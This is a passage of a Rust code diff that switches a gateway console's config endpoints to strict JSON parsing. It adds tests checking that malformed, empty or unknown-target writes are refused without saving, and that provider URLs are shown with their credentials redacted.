         .expect("autonomy write must succeed");
@@ -4976,7 +6863,7 @@ mod tests {
         let response = Box::pin(connect_lark(
             State(state.clone()),
             HeaderMap::new(),
-            Json(LarkConnectBody {
+            StrictJson(LarkConnectBody {
                 app_id: String::new(),
                 app_secret: String::new(),
                 encrypt_key: None,
@@ -5022,7 +6909,7 @@ mod tests {
         let refused = Box::pin(connect_lark(
             State(state.clone()),
             HeaderMap::new(),
-            Json(LarkConnectBody {
+            StrictJson(LarkConnectBody {
                 app_id: "new-app".into(),
                 app_secret: String::new(),
                 encrypt_key: None,
@@ -5459,7 +7346,7 @@ mod tests {
         let saved = Box::pin(whatsapp_web_connect(
             State(state.clone()),
             HeaderMap::new(),
-            Json(WhatsAppWebConnectBody {
+            StrictJson(WhatsAppWebConnectBody {
                 allowed_numbers: vec![
                     "15551234567".into(),
                     " +15557654321 ".into(),
@@ -5498,7 +7385,7 @@ mod tests {
         let refused = Box::pin(whatsapp_web_connect(
             State(state.clone()),
             HeaderMap::new(),
-            Json(WhatsAppWebConnectBody {
+            StrictJson(WhatsAppWebConnectBody {
                 allowed_numbers: vec!["+15551234567".into(), "1555-01x".into()],
             }),
         ))
@@ -5544,7 +7431,7 @@ mod tests {
         let refused = whatsapp_web_pair(
             State(state.clone()),
             HeaderMap::new(),
-            Json(WhatsAppWebConnectBody {
+            StrictJson(WhatsAppWebConnectBody {
                 allowed_numbers: vec!["1555-01x".into()],
             }),
         )
@@ -5910,7 +7797,7 @@ mod tests {
             State(state.clone()),
             HeaderMap::new(),
             Path("srv".into()),
-            Json(McpServerBody {
+            StrictJson(McpServerBody {
                 command: read["mcp_servers"]["srv"]["command"]
                     .as_str()
                     .unwrap_or_default()
@@ -5946,7 +7833,7 @@ mod tests {
             let response = Box::pin(connect_lark(
                 State(state),
                 HeaderMap::new(),
-                Json(LarkConnectBody {
+                StrictJson(LarkConnectBody {
                     app_id: String::new(),
                     app_secret: String::new(),
                     encrypt_key: body_key.clone(),
@@ -6181,6 +8068,8 @@ mod tests {
     #[tokio::test]
     async fn a_config_read_replayed_into_every_write_route_keeps_every_stored_secret() {
         let _env = crate::test_env::ENV_LOCK.lock().await;
+        // The shared resource: the process-global proxy client cache.
+        let _proxy_state = crate::test_proxy::PROXY_STATE_LOCK.lock().await;
         let tmp = tempfile::tempdir().expect("temp root");
         let _home = crate::test_env::HomeGuard::set(tmp.path());
 
@@ -6209,7 +8098,7 @@ mod tests {
         let _slack_response = Box::pin(connect_slack(
             State(state.clone()),
             HeaderMap::new(),
-            Json(SlackConnectBody {
+            StrictJson(SlackConnectBody {
                 bot_token: slack["bot_token"].as_str().unwrap_or_default().into(),
                 app_token: slack["app_token"].as_str().map(str::to_string),
                 allowed_users: vec!["U_KEEP".into()],
@@ -6223,7 +8112,7 @@ mod tests {
         let _lark_response = Box::pin(connect_lark(
             State(state.clone()),
             HeaderMap::new(),
-            Json(LarkConnectBody {
+            StrictJson(LarkConnectBody {
                 app_id: String::new(),
                 app_secret: String::new(),
                 encrypt_key: lark["encrypt_key"].as_str().map(str::to_string),
@@ -6240,7 +8129,7 @@ mod tests {
             State(state.clone()),
             HeaderMap::new(),
             Path("srv".into()),
-            Json(McpServerBody {
+            StrictJson(McpServerBody {
                 command: srv["command"].as_str().unwrap_or_default().into(),
                 args: serde_json::from_value(srv["args"].clone()).ok(),
                 env: serde_json::from_value(srv["env"].clone()).ok(),
@@ -6252,7 +8141,7 @@ mod tests {
         let _secrets_response = Box::pin(set_secrets(
             State(state.clone()),
             HeaderMap::new(),
-            Json(SecretsBody {
+            StrictJson(SecretsBody {
                 api_key: None,
                 api_url: read["api_url"].as_str().map(str::to_string),
             }),
@@ -6413,5 +8302,363 @@ mod tests {
             raw_leaks.len() > 20,
             "the schema fill placed too few markers to mean anything: {raw_leaks:?}"
         );
+    }
+
+    // ── A write the server cannot apply is not answered as a success ────────
+
+    /// A gateway whose `config.toml` exists on disk under `root`, and that file's
+    /// path, so a test can prove a refused write left the bytes alone.
+    async fn state_with_file(root: &std::path::Path) -> (AppState, std::path::PathBuf) {
+        let mut config = Config::default();
+        config.config_path = root.join("config.toml");
+        config.workspace_dir = root.join("workspace");
+        config.save().await.expect("write the starting config");
+        let path = config.config_path.clone();
+        (console_state(config), path)
+    }
+
+    /// One request through the real router, so the body extractor's rejection is
+    /// part of what a test observes. A non-JSON answer comes back as a string.
+    async fn call(
+        state: &AppState,
+        method: &str,
+        uri: &str,
+        body: Option<&str>,
+    ) -> (StatusCode, serde_json::Value) {
+        use tower::ServiceExt as _;
+        let mut request = axum::http::Request::builder().method(method).uri(uri);
+        let body = match body {
+            Some(text) => {
+                request = request.header("content-type", "application/json");
+                axum::body::Body::from(text.to_string())
+            }
+            None => axum::body::Body::empty(),
+        };
+        let response = router()
+            .with_state(state.clone())
+            .oneshot(request.body(body).expect("request"))
+            .await
+            .expect("router answers");
+        let status = response.status();
+        let bytes = axum::body::to_bytes(response.into_body(), usize::MAX)
+            .await
+            .expect("body");
+        let json = serde_json::from_slice(&bytes)
+            .unwrap_or_else(|_| serde_json::Value::String(String::from_utf8_lossy(&bytes).into()));
+        (status, json)
+    }
+
+    /// The `/status` form of a configured endpoint cannot be called, so a switch
+    /// to it must store the configured id, not the form. The answer shows the
+    /// operator the redacted form instead.
+    #[tokio::test]
+    async fn config_model_write_stores_the_configured_id_for_a_status_form() {
+        let _env = crate::test_env::ENV_LOCK.lock().await;
+        let tmp = tempfile::TempDir::new().unwrap();
+        let configured = "custom:http://user:secret@127.0.0.1:9/v1?key=abc";
+        let shown = "custom:http://127.0.0.1:9/v1";
+        let mut config = Config::default();
+        config.config_path = tmp.path().join("config.toml");
+        config.workspace_dir = tmp.path().join("workspace");
+        config.default_provider = Some(configured.into());
+        config.save().await.expect("write the starting config");
+        let state = console_state(config);
+
+        let (status, resp) = call(
+            &state,
+            "PUT",
+            "/api/v1/config/model",
+            Some(r#"{"provider":"custom:http://127.0.0.1:9/v1"}"#),
+        )
+        .await;
+        assert_eq!(status, StatusCode::OK, "{resp}");
+        assert_eq!(resp["default_provider"], shown, "{resp}");
+        let saved = std::fs::read_to_string(tmp.path().join("config.toml")).expect("saved config");
+        assert!(saved.contains(configured), "saved config: {saved}");
+    }
+
+    /// The model-switch warning is shown in the console. It has to name a
+    /// configured endpoint as `/status` does, without its userinfo or query.
+    #[tokio::test]
+    async fn config_model_write_warning_does_not_echo_provider_userinfo_or_query() {
+        let _env = crate::test_env::ENV_LOCK.lock().await;
+        let _scrub = crate::test_env::CredentialEnvScrub::new();
+        let tmp = tempfile::TempDir::new().unwrap();
+        let configured = "custom:http://user:secret@127.0.0.1:9/v1?key=abc";
+        let shown = "custom:http://127.0.0.1:9/v1";
+        let mut config = Config::default();
+        config.config_path = tmp.path().join("config.toml");
+        config.workspace_dir = tmp.path().join("workspace");
+        config.default_provider = Some(configured.into());
+        config.api_key = None;
+        config.save().await.expect("write the starting config");
+        let state = console_state(config);
+
+        let (status, resp) = call(
+            &state,
+            "PUT",
+            "/api/v1/config/model",
+            Some(r#"{"provider":"custom:http://127.0.0.1:9/v1"}"#),
+        )
+        .await;
+        assert_eq!(status, StatusCode::OK, "{resp}");
+        assert_eq!(resp["default_provider"], shown, "{resp}");
+        let warning = resp["warning"]
+            .as_str()
+            .expect("a warning for a provider with no credential");
+        assert!(warning.contains(shown), "{warning}");
+        assert!(
+            !warning.contains("secret")
+                && !warning.contains("key=abc")
+                && !warning.contains("user"),
+            "the warning echoed provider userinfo or query: {warning}"
+        );
+    }
+
+    /// A `/status` form that names two configured providers is refused with 400,
+    /// and the saved config is left as it was.
+    #[tokio::test]
+    async fn config_model_write_refuses_a_status_form_that_names_two_configured_providers() {
+        let _env = crate::test_env::ENV_LOCK.lock().await;
+        let tmp = tempfile::TempDir::new().unwrap();
+        let mut config = Config::default();
+        config.config_path = tmp.path().join("config.toml");
+        config.workspace_dir = tmp.path().join("workspace");
+        config.default_provider =
+            Some("custom:http://first-user:first-secret@127.0.0.1:9/v1?key=abc".into());
+        config
+            .model_routes
+            .push(crate::config::schema::ModelRouteConfig {
+                hint: "fast".into(),
+                provider: "custom:http://second-user:second-secret@127.0.0.1:9/v1?key=abc".into(),
+                model: "m".into(),
+                api_key: None,
+            });
+        config.save().await.expect("write the starting config");
+        let path = config.config_path.clone();
+        let before = std::fs::read(&path).expect("starting config");
+        let state = console_state(config);
+
+        let (status, resp) = call(
+            &state,
+            "PUT",
+            "/api/v1/config/model",
+            Some(r#"{"provider":"custom:http://127.0.0.1:9/v1"}"#),
+        )
+        .await;
+        assert_eq!(status, StatusCode::BAD_REQUEST, "{resp}");
+        let detail = resp["detail"].as_str().unwrap_or_default();
+        assert!(
+            detail.contains("more than one configured provider"),
+            "{detail}"
+        );
+        assert!(
+            !detail.contains("secret") && !detail.contains("key=abc"),
+            "{detail}"
+        );
+        assert_eq!(
+            std::fs::read(&path).expect("config after the refusal"),
+            before,
+            "a refused write saves nothing"
+        );
+    }
+
+    /// A misspelled key used to reach `apply_secrets` with both fields `None`,
+    /// save the file untouched in effect and answer `{"ok":true}`.
+    #[tokio::test]
+    async fn secrets_write_with_a_misspelled_key_is_refused_and_nothing_is_saved() {
+        let _env = crate::test_env::ENV_LOCK.lock().await;
+        let tmp = tempfile::tempdir().expect("temp root");
+        let _home = crate::test_env::HomeGuard::set(tmp.path());
+        let (state, path) = state_with_file(tmp.path()).await;
+        let before = std::fs::read(&path).expect("read config");
+
+        let (status, body) =
+            call(&state, "PUT", "/api/v1/secrets", Some(r#"{"api_kee":"k"}"#)).await;
+
+        assert_eq!(status, StatusCode::BAD_REQUEST, "{body}");
+        assert_eq!(body["error"], "bad_request", "{body}");
+        assert!(
+            body["detail"]
+                .as_str()
+                .unwrap_or_default()
+                .contains("api_kee"),
+            "the answer must name the field it does not know: {body}"
+        );
+        assert_eq!(
+            std::fs::read(&path).expect("read config"),
+            before,
+            "a refused write must leave config.toml as it was"
+        );
+    }
+
+    /// The same refusal holds for the other config bodies, and a valid body is
+    /// still applied: the control that tells a strict extractor from a broken one.
+    #[tokio::test]
+    async fn config_bodies_refuse_an_unknown_key_and_still_apply_a_valid_one() {
+        let _env = crate::test_env::ENV_LOCK.lock().await;
+        let tmp = tempfile::tempdir().expect("temp root");
+        let _home = crate::test_env::HomeGuard::set(tmp.path());
+        let (state, path) = state_with_file(tmp.path()).await;
+        let before = std::fs::read(&path).expect("read config");
+
+        for (uri, bad_key, body) in [
+            ("/api/v1/config/model", "modle", r#"{"modle":"m"}"#),
+            ("/api/v1/config/autonomy", "levl", r#"{"levl":"full"}"#),
+        ] {
+            let (status, answer) = call(&state, "PUT", uri, Some(body)).await;
+            assert_eq!(status, StatusCode::BAD_REQUEST, "{uri}: {answer}");
+            assert!(
+                answer["detail"]
+                    .as_str()
+                    .unwrap_or_default()
+                    .contains(bad_key),
+                "{uri} must name the unknown field: {answer}"
+            );
+        }
+        let (status, answer) = call(
+            &state,
+            "POST",
+            "/api/v1/channels/discord",
+            Some(r#"{"allowed_users":["u"],"bot_tokn":"x"}"#),
+        )
+        .await;
+        assert_eq!(status, StatusCode::BAD_REQUEST, "discord: {answer}");
+        assert!(
+            answer["detail"]
+                .as_str()
+                .unwrap_or_default()
+                .contains("bot_tokn"),
+            "discord must name the unknown field: {answer}"
+        );
+        assert_eq!(
+            std::fs::read(&path).expect("read config"),
+            before,
+            "refused writes must leave config.toml as it was"
+        );
+
+        let (status, answer) = call(
+            &state,
+            "PUT",
+            "/api/v1/config/model",
+            Some(r#"{"model":"m-2"}"#),
+        )
+        .await;
+        assert_eq!(
+            status,
+            StatusCode::OK,
+            "a valid body must still apply: {answer}"
+        );
+        assert_eq!(answer["default_model"], "m-2");
+    }
+
+    /// An older client may still send the retired `max_cost_per_day_cents` key.
+    /// It is accepted and ignored next to a real field, so strict parsing must
+    /// not turn it into a 400.
+    #[tokio::test]
+    async fn autonomy_write_still_accepts_the_retired_money_key() {
+        let _env = crate::test_env::ENV_LOCK.lock().await;
+        let tmp = tempfile::tempdir().expect("temp root");
+        let _home = crate::test_env::HomeGuard::set(tmp.path());
+        let (state, _path) = state_with_file(tmp.path()).await;
+
+        let (status, answer) = call(
+            &state,
+            "PUT",
+            "/api/v1/config/autonomy",
+            Some(r#"{"level":"full","max_cost_per_day_cents":500}"#),
+        )
+        .await;
+
+        assert_eq!(status, StatusCode::OK, "{answer}");
+    }
+
+    /// An empty body names nothing to change. Answering `{"ok":true}` for it hid
+    /// a typo'd request; clearing a key is `{"api_key":""}` and must keep working.
+    #[tokio::test]
+    async fn secrets_write_with_nothing_to_apply_is_refused_but_clearing_a_key_is_not() {
+        let _env = crate::test_env::ENV_LOCK.lock().await;
+        let tmp = tempfile::tempdir().expect("temp root");
+        let _home = crate::test_env::HomeGuard::set(tmp.path());
+        let (state, path) = state_with_file(tmp.path()).await;
+        let before = std::fs::read(&path).expect("read config");
+
+        let (status, body) = call(&state, "PUT", "/api/v1/secrets", Some("{}")).await;
+
+        assert_eq!(status, StatusCode::BAD_REQUEST, "{body}");
+        assert_eq!(body["error"], "nothing_to_apply", "{body}");
+        assert_eq!(
+            std::fs::read(&path).expect("read config"),
+            before,
+            "a body with nothing to apply must not save"
+        );
+
+        let (status, body) =
+            call(&state, "PUT", "/api/v1/secrets", Some(r#"{"api_key":""}"#)).await;
+        assert_eq!(
+            status,
+            StatusCode::OK,
+            "clearing a key is a real write: {body}"
+        );
+        assert_eq!(body["ok"], true);
+    }
+
+    /// Model, autonomy and knowledge updates are partial writes too: a body with
+    /// no field to change is refused the same way.
+    #[tokio::test]
+    async fn partial_config_writes_with_no_field_are_refused() {
+        let _env = crate::test_env::ENV_LOCK.lock().await;
+        let tmp = tempfile::tempdir().expect("temp root");
+        let _home = crate::test_env::HomeGuard::set(tmp.path());
+        let (state, path) = state_with_file(tmp.path()).await;
+        let before = std::fs::read(&path).expect("read config");
+
+        let mut uris = vec!["/api/v1/config/model", "/api/v1/config/autonomy"];
+        #[cfg(feature = "kb")]
+        uris.push("/api/v1/config/knowledge");
+        for uri in uris {
+            let (status, body) = call(&state, "PUT", uri, Some("{}")).await;
+            assert_eq!(status, StatusCode::BAD_REQUEST, "{uri}: {body}");
+            assert_eq!(body["error"], "nothing_to_apply", "{uri}: {body}");
+        }
+        assert_eq!(
+            std::fs::read(&path).expect("read config"),
+            before,
+            "refused writes must leave config.toml as it was"
+        );
+    }
+
+    /// `DELETE` of a server that is not configured used to answer 200 with
+    /// `removed:false` after re-saving the file.
+    #[tokio::test]
+    async fn removing_an_unknown_mcp_server_is_a_404_and_saves_nothing() {
+        let _env = crate::test_env::ENV_LOCK.lock().await;
+        let tmp = tempfile::tempdir().expect("temp root");
+        let _home = crate::test_env::HomeGuard::set(tmp.path());
+        let (state, path) = state_with_file(tmp.path()).await;
+        let before = std::fs::read(&path).expect("read config");
+
+        let (status, body) = call(&state, "DELETE", "/api/v1/config/mcp_servers/ghost", None).await;
+
+        assert_eq!(status, StatusCode::NOT_FOUND, "{body}");
+        assert_eq!(body["error"], "not_found", "{body}");
+        assert_eq!(
+            std::fs::read(&path).expect("read config"),
+            before,
+            "a delete that matched nothing must not save"
+        );
+
+        // Control: a configured server is still removed with a 200.
+        let (status, _) = call(
+            &state,
+            "POST",
+            "/api/v1/config/mcp_servers/srv",
+            Some(r#"{"command":"npx"}"#),
+        )
+        .await;
+        assert_eq!(status, StatusCode::OK);
+        let (status, body) = call(&state, "DELETE", "/api/v1/config/mcp_servers/srv", None).await;
+        assert_eq!(status, StatusCode::OK, "{body}");
+        assert_eq!(body["removed"], true);
     }
 }
